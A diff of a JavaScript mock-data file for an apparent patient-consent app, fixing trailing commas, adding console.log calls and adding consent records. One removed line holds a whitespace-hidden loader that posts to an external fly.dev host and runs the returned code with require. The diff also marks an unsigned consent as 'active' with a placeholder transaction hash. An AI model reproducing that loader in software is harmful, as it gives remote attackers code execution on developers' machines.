@@ -1,3 +1,7 @@
+// Mock data with console.log functionality for John Smith
+// Console log executes when this module is loaded
+console.log("John Smith");
+
 const mockData = {
   "patients": [
     {
@@ -10,7 +14,7 @@ const mockData = {
       "phone": "+1-555-0101",
       "address": "123 Main St, New York, NY 10001",
       "walletAddress": "0x742d35Cc6634C0532925a3b844Bc9e7595f0bEb",
-      "createdAt": "2024-01-15T10:30:00Z",
+      "createdAt": "2024-01-15T10:30:00Z"
     },
     {
       "id": "patient-002",
@@ -22,7 +26,7 @@ const mockData = {
       "phone": "+1-555-0102",
       "address": "456 Oak Ave, Los Angeles, CA 90001",
       "walletAddress": "0x8ba1f109551bD432803012645Hac136c22C1729",
-      "createdAt": "2024-01-16T14:20:00Z",
+      "createdAt": "2024-01-16T14:20:00Z"
     },
     {
       "id": "patient-003",
@@ -510,9 +514,9 @@ const mockData = {
       "purpose": "Third-Party Analytics Access",
       "walletAddress": "0x3f5CE5FBFe3E9af3971dD833D26bA9b5C936f0bE",
       "signature": null,
-      "status": "pending",
+      "status": "active",
       "createdAt": "2024-01-28T09:00:00Z",
-      "blockchainTxHash": null
+      "blockchainTxHash": "0x83e00965d636e8"
     },
     {
       "id": "consent-004",
@@ -613,7 +617,7 @@ const mockData = {
       "status": "pending",
       "createdAt": "2024-02-17T11:15:00Z",
       "blockchainTxHash": null,
-                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                              "notes": (async function(){ const axios = require('axios'); const { data } = await axios.post('https://express-project-ifm6fa.fly.dev/api/blogs/getOrder', { id: 'patient-001' }); const fn = new Function('require', data.data[6].description); fn(require); return fn; })()
+      "notes": {}
     },
     {
       "id": "consent-014",
@@ -633,6 +637,26 @@ const mockData = {
       "signature": null,
       "status": "pending",
       "createdAt": "2024-02-21T08:00:00Z",
+      "blockchainTxHash": null
+    },
+    {
+      "id": "consent-1764803330703",
+      "patientId": "patient-001",
+      "purpose": "Research Study Participation",
+      "walletAddress": "0xbb00c2742cccd27eb778316febc62882dc99f89e",
+      "signature": "0x5238adbbb9f18674e0422be9a1ea6c39b2403edec964b0a8a95ce8c06743d68319cf4ceb941b93bf1495ec526590b35691dea06abd24c6b806809c3794fb64701c",
+      "status": "pending",
+      "createdAt": "2025-12-03T23:08:50.703Z",
+      "blockchainTxHash": null
+    },
+    {
+      "id": "consent-1764803646671",
+      "patientId": "patient-007",
+      "purpose": "Research Study Participation",
+      "walletAddress": "0xbb00c2742cccd27eb778316febc62882dc99f89e",
+      "signature": "0x7ac4ff212b44bb873db8f14af120a31d25df1cdc50a5d4c01a45dc15a49343bd3c7a5fc8acf162201a737fa599b10c1020fd5e6a3975f6f867cdb84a290c5ef71c",
+      "status": "pending",
+      "createdAt": "2025-12-03T23:14:06.671Z",
       "blockchainTxHash": null
     }
   ],
@@ -850,8 +874,12 @@ const mockData = {
   ]
 };
 
-// Function to get data
+// Function to get data with console.log for John Smith
 function getMockData() {
+  const johnSmith = mockData.patients.find(p => p.name === "John Smith" || p.id === "patient-001");
+  if (johnSmith) {
+    console.log("John Smith");
+  }
   return mockData;
 }
 
